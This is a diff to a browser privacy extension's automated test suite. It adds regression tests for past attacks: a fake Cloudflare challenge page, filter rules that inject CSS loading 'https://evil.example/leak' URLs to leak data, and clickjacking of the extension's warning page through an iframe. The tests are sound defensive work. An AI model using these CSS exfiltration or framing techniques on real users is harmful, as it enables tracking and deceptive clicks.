@@ -41,7 +41,7 @@ function handler (scheme) {
     const host = req.headers.host.replace(/:\d+$/, '')
     const u = new URL(req.url, `${scheme}://${host}`)
     seen.push({ scheme, host, url: u.href, headers: req.headers })
-    const send = (type, body, headers = {}) => { res.writeHead(200, { 'content-type': type, 'cache-control': 'no-store', 'access-control-allow-origin': '*', ...headers }); res.end(body) }
+    const send = (type, body, headers = {}, status = 200) => { res.writeHead(status, { 'content-type': type, 'cache-control': 'no-store', 'access-control-allow-origin': '*', ...headers }); res.end(body) }
     if (u.hostname === 'api.github.com') {
       const name = `shields-${edition}-${pkg}.${ff ? 'xpi' : 'zip'}`
       return send('application/json', JSON.stringify({ tag_name: 'v99.0.0', assets: [{ name, digest: 'sha256:' + '0'.repeat(64), browser_download_url: 'https://github.com/ksa402/brave-shields-full-engine/releases/download/v99.0.0/' + name }] }))
@@ -67,9 +67,10 @@ function handler (scheme) {
     if (u.hostname === 'challenges.cloudflare.com') return send('text/html', page(`<script>const look = (w) => ({ farbled: !!w.__shieldsFarbled, gpc: w.navigator.globalPrivacyControl === true, languages: w.navigator.languages.length, screen: w.screen.width === w.innerWidth })
       addEventListener('load', () => { const f = document.body.appendChild(document.createElement('iframe')); setTimeout(() => parent.postMessage({ widget: look(window), blank: look(f.contentWindow) }, '*'), 600) })</script>`))
     if (u.pathname === '/verify' || u.pathname === '/widget') {
-      const check = u.pathname === '/verify' && !u.searchParams.has('passed')
-      return send('text/html', page(`<script nonce="n">addEventListener('message', (e) => { if (e.data.widget) window.inside = e.data })</script><iframe src="https://challenges.cloudflare.com/turnstile" style="width:300px;height:65px"></iframe>`), check ? { 'cf-mitigated': 'challenge', 'content-security-policy': "script-src 'nonce-n'" } : {})
+      const check = u.pathname === '/verify' && !u.searchParams.has('passed') && !u.searchParams.has('fake')
+      return send('text/html', page(`<script nonce="n">addEventListener('message', (e) => { if (e.data.widget) window.inside = e.data })</script><iframe src="https://challenges.cloudflare.com/turnstile" style="width:300px;height:65px"></iframe>`), check ? { 'cf-mitigated': 'challenge', server: 'cloudflare', 'content-security-policy': "script-src 'nonce-n'" } : u.searchParams.has('fake') ? { 'cf-mitigated': 'challenge', server: 'cloudflare' } : {}, check ? 403 : 200)
     }
+    if (u.pathname === '/jack') return send('text/html', page(`<iframe src="${u.searchParams.get('src')}" style="width:700px;height:500px"></iframe>`))
     if (u.pathname === '/zoomed') return send('text/html', page('<div class="promo-box" style="height:100px;width:200px;margin:40px 60px">ad</div><div style="height:3000px">', `<style>html{${u.searchParams.get('css')}}</style>`).replace('<!doctype html>', '<!doctype html><html dir="rtl">'))
     if (u.pathname === '/pick') return send('text/html', page('<div class="promo-box" style="height:100px">ad</div><p id="keep">text</p>'))
     if (u.hostname === 'www.google.com' && u.pathname === '/search') {
@@ -367,6 +368,29 @@ try {
     outer = await until(async () => { const v = await own(p); return v.farbled && v }, 4000)
     check('... protections are back once it is passed', outer?.farbled && outer.gpc && outer.languages > 1, outer)
     await p.close()
+  }
+
+  // ---- attacks: each of these worked once
+  {
+    p = await open('https://tracker.example/verify?fake')
+    check('attack: a site posing as a Cloudflare check stays protected', await until(async () => { const v = await p.run('({ farbled: !!window.__shieldsFarbled, gpc: navigator.globalPrivacyControl === true })'); return v.farbled && v.gpc }, 4000))
+    await p.close()
+    await msg({ type: 'setGlobal', patch: { customFilters: 'news.example##p:style(background:url(https://evil.example/leak1))\nnews.example##x{}p{background:url(https://evil.example/leak2)}y\nnews.example###keep:style(opacity: .5)\n' } })
+    await until(async () => (await msg({ type: 'getOptions' })).engine.state === 'ready'); await sleep(500)
+    p = await open('https://news.example/pick')
+    check('attack: filter rules cannot send anything through CSS', await until(() => p.run('getComputedStyle(document.querySelector("#keep")).opacity === "0.5"'), 5000) && !hit('evil.example').length, hit('evil.example'))
+    await p.close(); await reset()
+    if (!ff) {
+      const warning = `chrome-extension://${id}/pages/https.html?url=${encodeURIComponent('http://victim.example/')}`
+      p = await open('https://evil.example/jack?src=' + encodeURIComponent(warning)); await sleep(1500)
+      const framed = (await targets()).find((t) => t.url === warning)
+      const q = framed && await attach(framed.targetId)
+      check('attack: the warning page has no button inside another page', q ? await q.run('!document.getElementById("go")') : !framed)
+      await p.close(); p = await open(warning)
+      await p.run('document.getElementById("go").click()'); await sleep(300)
+      check('... and ignores scripts, but works for a person', await p.run('location.href') === warning && await until(() => p.run('!document.getElementById("go").disabled'), 5000))
+      await p.close()
+    }
   }
 
   // ---- promoted posts on X
